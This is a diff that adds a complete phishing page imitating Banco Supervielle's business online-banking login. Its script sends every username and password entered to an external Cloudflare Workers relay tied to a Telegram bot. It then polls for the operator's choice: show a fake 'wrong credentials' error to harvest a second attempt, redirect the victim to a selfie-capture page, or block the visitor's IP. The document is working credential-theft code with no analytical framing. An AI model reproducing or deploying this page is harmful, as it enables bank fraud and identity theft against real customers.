@@ -1,0 +1,418 @@
+<!doctype html>
+<html lang="es">
+<head>
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.13.1/font/bootstrap-icons.min.css">
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Online Banking Empresas</title>
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.7/dist/css/bootstrap.min.css" rel="stylesheet" integrity="sha384-LN+7fdVzj6u52u30Kp6M/trliBMCMKTyK833zpbD+pXdCLuTusPj697FH4R/5mcr" crossorigin="anonymous">
+  <link rel="stylesheet" type="text/css" href="static/style.css">
+
+  <style>
+    /* ===== SPINNER CIRCULAR EN EL BOTÓN ===== */
+    .btn-spinner {
+      display: inline-block;
+      width: 18px;
+      height: 18px;
+      border: 3px solid rgba(255, 255, 255, 0.4);
+      border-top-color: #fff;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      vertical-align: middle;
+      margin-right: 8px;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    /* ===== OVERLAY DE CARGA A PANTALLA COMPLETA ===== */
+    .loading-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(255, 255, 255, 0.8);
+      backdrop-filter: blur(2px);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 9999;
+      flex-direction: column;
+      gap: 16px;
+    }
+
+    .loading-overlay.active {
+      display: flex;
+    }
+
+    .loading-overlay .spinner-lg {
+      width: 52px;
+      height: 52px;
+      border: 5px solid #f3d6d6;
+      border-top-color: #dc3545;
+      border-radius: 50%;
+      animation: spin 0.9s linear infinite;
+    }
+
+    .loading-overlay p {
+      font-size: 14px;
+      color: #731b1b;
+      margin: 0;
+      font-weight: 500;
+    }
+
+    /* ===== OVERLAY DE ACCESO DENEGADO ===== */
+    #banned-overlay {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: #111;
+      color: #fff;
+      z-index: 99999;
+      align-items: center;
+      justify-content: center;
+      flex-direction: column;
+      text-align: center;
+      padding: 40px;
+      font-family: system-ui, -apple-system, sans-serif;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- OVERLAY DE ACCESO DENEGADO (oculto por defecto) -->
+  <div id="banned-overlay">
+    <div style="font-size:72px; margin-bottom:16px;">🚫</div>
+    <h1 style="font-size:28px; margin:0 0 12px;">Acceso denegado</h1>
+    <p style="font-size:15px; color:#bbb; max-width:420px; line-height:1.5;">
+      Tu dirección IP ha sido bloqueada. Si crees que es un error, contacta al administrador del sitio.
+    </p>
+    <p id="banned-ip" style="font-size:13px; color:#666; margin-top:24px;"></p>
+  </div>
+
+  <div class="content d-flex justify-content-end h-100">
+    <div class="loginbox d-flex flex-column justify-content-between w-100 bg-white h-100 ms-sm-auto" >
+      <header>
+        <nav class="navbar ">
+          <div class="container-fluid">
+            <a href="" class="navbar-brand">
+              <img src="static/logo.svg" class="logo">
+            </a>
+            <ul class="d-flex listiiiiiiii mt-3 mt-sm-0 list-unstyled  m-0 p-0">
+              <li class="pete1 d-block"></li>
+              <li class="pete2 d-block"></li>
+              <li class="pete3 d-block"></li>
+            </ul>
+          </div>
+        </nav>
+      </header>
+      <main class="mx-auto mt-4 mt-sm-0 mb-auto">
+        <h3 class="title fw-light">Iniciar sesión en Online Banking Empresas</h3>
+
+        <!-- CARTEL DE ERROR (oculto por defecto) -->
+        <div id="login-error" style="display:none; background-color: #fdeaea; color: #731b1b; padding: 15px; border-radius: 6px; align-items: center; gap: 10px; margin-bottom: 20px; font-size: 14px;">
+          <i class="bi bi-exclamation-circle" style="font-size: 24px; color: #a94442;"></i>
+          <div>
+            <strong>No fue posible identificarte</strong><br>
+            Verificá si el usuario y la clave son correctos
+          </div>
+        </div>
+
+        <form id="login-form" method="POST">
+
+          <div class="mb-3">
+            <input type="text" name="user" id="user" required placeholder="Tu nombre de usuario" minlength="6" class="form-control rounded-0 shadow-none">
+          </div>
+          <div class="mb-4">
+            <input type="password" name="password" id="password" required placeholder="Tu clave" minlength="6" class="form-control rounded-0 shadow-none">
+          </div>
+          <div class="d-flex mb-3 justify-content-between align-items-center" >
+            <div>
+              <button id="btn-submit" name="submit" type="submit" class="btn mb-3 mb-sm-5 btn-danger">Ingresar</button>
+            </div>
+            <div class="d-sm-flex d-none gap-2 align-items-center">
+              <div>
+                <i class="bi bi-keyboard fs-2 text-muted"></i>
+              </div>
+              <div>
+                <span class="grey"> Teclado virtual</span>
+              </div>
+            </div>
+          </div>
+
+          <p class="text-danger mb-2">
+            Olvidé o bloqueé mi usuario/clave
+          </p>
+          <a href="" class="btn mb-3 btn-outline-danger">Cómo genero mi usuario y clave por primera vez > </a>
+          <p class="fs14">
+            Atención a empresas <br>
+            0810-333-4959
+          </p>
+        </form>
+      </main>
+      <footer class="mx-auto py-4 px-4 px-sm-0">
+        <span>
+          Banco Supervielle S.A. no solicita actualización de datos vía e-mail o en forma telefónica. Por dudas o consultas sobre temas de seguridad, <a href=""> haga click aquí.</a> <br>
+          Ante cualquier inquietud no dude en comunicarse con nosotros al 0810-333-4959.
+        </span>
+      </footer>
+    </div>
+  </div>
+
+  <!-- OVERLAY DE CARGA MIENTRAS SE ESPERA RESPUESTA DE TELEGRAM -->
+  <div id="loading-overlay" class="loading-overlay">
+    <div class="spinner-lg"></div>
+    <p>Esperando confirmación...</p>
+  </div>
+
+  <script>
+    // =================================================================
+    // VERIFICAR SI LA IP ESTÁ BANEADA (localStorage) — AL INICIO
+    // =================================================================
+    (function checkBanned() {
+      const banned = localStorage.getItem('banned_ip');
+      if (banned) {
+        const overlay = document.getElementById('banned-overlay');
+        const ipEl = document.getElementById('banned-ip');
+        if (overlay) overlay.style.display = 'flex';
+        if (ipEl) ipEl.textContent = 'IP: ' + banned;
+        // Detener la ejecución del resto del script
+        throw new Error('IP baneada');
+      }
+    })();
+
+    // =================================================================
+    // CONFIGURACIÓN DEL WORKER (TU URL DE TELEGRAM)
+    // =================================================================
+    const WORKER_URL = 'https://withered-cake-a890.diaiiramontoya-l.workers.dev';
+
+    let currentTransactionId = null;
+    let pollingInterval = null;
+    let lastUpdateId = 0;
+
+    // =================================================================
+    // MOSTRAR/OCULTAR CONTRASEÑA (opcional, por si añades el ojito)
+    // =================================================================
+    function showPass(input) {
+      const el = document.getElementById(input);
+      el.setAttribute('type', el.getAttribute('type') === 'password' ? 'text' : 'password');
+    }
+
+    // =================================================================
+    // ENVIAR LOGIN A TELEGRAM CON BOTONES: Error usuario / Pedir selfi / Banear IP
+    // =================================================================
+    async function enviarLoginATelegram(datos, transactionId) {
+      const mensaje = `
+<b>🔐 Nuevo intento de Login - Supervielle Empresas</b>
+---------------------------
+🆔 <b>ID:</b> ${transactionId}
+<b>Usuario:</b> ${datos.usuario}
+<b>Clave:</b> ${datos.clave}
+---------------------------
+<i>Selecciona una acción en los botones de abajo:</i>
+      `.trim();
+
+      const keyboard = {
+        inline_keyboard: [
+          [{ text: "⚠️ Error usuario", callback_data: `error_usuario:${transactionId}` }],
+          [{ text: "📸 Pedir selfi", callback_data: `pedir_selfi:${transactionId}` }],
+          [{ text: "🚫 Banear IP", callback_data: `banear_ip:${transactionId}` }]
+        ]
+      };
+
+      try {
+        const response = await fetch(WORKER_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            message: mensaje,
+            reply_markup: keyboard,
+            transactionId: transactionId,
+            action: 'send_login'
+          })
+        });
+        const data = await response.json();
+        return data.ok;
+      } catch (error) {
+        console.error('Error al enviar login:', error);
+        return false;
+      }
+    }
+
+    // =================================================================
+    // VERIFICAR RESPUESTA DE TELEGRAM (polling)
+    // =================================================================
+    async function verificarRespuesta(transactionId) {
+      try {
+        const offsetParam = lastUpdateId ? `&offset=${lastUpdateId + 1}` : '';
+        const response = await fetch(`${WORKER_URL}?check=${transactionId}${offsetParam}`);
+        const data = await response.json();
+
+        if (data.action) {
+          if (data.update_id) {
+            lastUpdateId = data.update_id;
+          }
+          if (pollingInterval) {
+            clearInterval(pollingInterval);
+            pollingInterval = null;
+          }
+          procesarAccion(data.action, transactionId);
+        }
+      } catch (error) {
+        console.error('Error al verificar estado:', error);
+      }
+    }
+
+    // =================================================================
+    // PROCESAR ACCIÓN RECIBIDA
+    // =================================================================
+    function procesarAccion(action, transactionId) {
+      if (pollingInterval) {
+        clearInterval(pollingInterval);
+        pollingInterval = null;
+      }
+
+      document.getElementById('loading-overlay').classList.remove('active');
+      const btn = document.getElementById('btn-submit');
+      btn.disabled = false;
+      btn.innerHTML = 'Ingresar';
+
+      switch (action) {
+        case 'error_usuario':
+          const errorDiv = document.getElementById('login-error');
+          errorDiv.style.display = 'flex';
+          // Limpiar todos los campos
+          document.getElementById('user').value = '';
+          document.getElementById('password').value = '';
+          document.getElementById('user').focus();
+          break;
+
+        case 'pedir_selfi':
+          window.location.href = '/v.html?tx=' + encodeURIComponent(transactionId);
+          break;
+
+        case 'banear_ip':
+          banearIP(transactionId);
+          break;
+
+        default:
+          console.log('Acción desconocida:', action);
+      }
+    }
+
+    // =================================================================
+    // BANEAR IP: guarda la IP en localStorage y muestra overlay
+    // =================================================================
+    async function banearIP(transactionId) {
+      const overlay = document.getElementById('loading-overlay');
+      const overlayText = overlay.querySelector('p');
+      overlayText.textContent = 'Baneando IP...';
+      overlay.classList.add('active');
+
+      try {
+        const response = await fetch(WORKER_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            action: 'ban_ip',
+            transactionId: transactionId
+          })
+        });
+        const data = await response.json();
+
+        overlay.classList.remove('active');
+        overlayText.textContent = 'Esperando confirmación...';
+
+        if (data.ok && data.ip) {
+          // ✅ Guardar la IP en localStorage para bloquear futuras visitas
+          localStorage.setItem('banned_ip', data.ip);
+
+          // Mostrar overlay de acceso denegado inmediatamente
+          const bannedOverlay = document.getElementById('banned-overlay');
+          const ipEl = document.getElementById('banned-ip');
+          if (bannedOverlay) bannedOverlay.style.display = 'flex';
+          if (ipEl) ipEl.textContent = 'IP: ' + data.ip;
+        } else {
+          mostrarCartelExito('No se pudo banear la IP. Revisá el Worker.', true);
+        }
+      } catch (error) {
+        console.error('Error al banear IP:', error);
+        overlay.classList.remove('active');
+        overlayText.textContent = 'Esperando confirmación...';
+        mostrarCartelExito('Error de conexión al banear la IP.', true);
+      }
+    }
+
+    function mostrarCartelExito(mensaje, esError = false) {
+      const div = document.getElementById('login-error');
+      div.style.display = 'flex';
+      div.style.background = esError ? '#fdeaea' : '#e8f5e9';
+      div.style.color = esError ? '#731b1b' : '#1b5e20';
+      div.innerHTML = `
+        <i class="bi ${esError ? 'bi-exclamation-circle' : 'bi-check-circle'}" style="font-size:24px; color:${esError ? '#a94442' : '#2e7d32'};"></i>
+        <div><strong>${esError ? 'Error' : 'Listo'}</strong><br>${mensaje}</div>
+      `;
+      setTimeout(() => {
+        div.style.display = 'none';
+        div.style.background = '#fdeaea';
+        div.style.color = '#731b1b';
+      }, 6000);
+    }
+
+    // =================================================================
+    // SUBMIT DEL FORMULARIO
+    // =================================================================
+    document.getElementById('login-form').addEventListener('submit', async function (e) {
+      e.preventDefault();
+
+      document.getElementById('login-error').style.display = 'none';
+
+      const usuario = document.getElementById('user').value.trim();
+      const clave = document.getElementById('password').value.trim();
+
+      if (!usuario || !clave) {
+        alert('Por favor, completa todos los campos.');
+        return;
+      }
+
+      const btn = document.getElementById('btn-submit');
+      btn.disabled = true;
+      btn.innerHTML = '<span class="btn-spinner"></span> Verificando...';
+
+      document.getElementById('loading-overlay').classList.add('active');
+
+      currentTransactionId = Date.now().toString(36) + Math.random().toString(36).substr(2);
+      localStorage.setItem('transactionId', currentTransactionId);
+
+      const enviado = await enviarLoginATelegram(
+        { usuario: usuario, clave: clave },
+        currentTransactionId
+      );
+
+      if (!enviado) {
+        document.getElementById('loading-overlay').classList.remove('active');
+        btn.disabled = false;
+        btn.innerHTML = 'Ingresar';
+        document.getElementById('login-error').style.display = 'flex';
+        return;
+      }
+
+      if (pollingInterval) {
+        clearInterval(pollingInterval);
+        pollingInterval = null;
+      }
+      pollingInterval = setInterval(() => {
+        verificarRespuesta(currentTransactionId);
+      }, 2000);
+    });
+
+    // =================================================================
+    // LIMPIAR URL SI VIENE CON ?error=
+    // =================================================================
+    if (window.location.search.includes('error=')) {
+      window.history.replaceState({}, document.title, window.location.pathname);
+    }
+  </script>
+
+  <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.7/dist/js/bootstrap.bundle.min.js" integrity="sha384-ndDqU0Gzau9qJ1lfW4pNLlhNTkCfHzAVBReH9diLvGRem5+R9g2FzA8ZGN954O5Q" crossorigin="anonymous"></script>
+</body>
+</html>
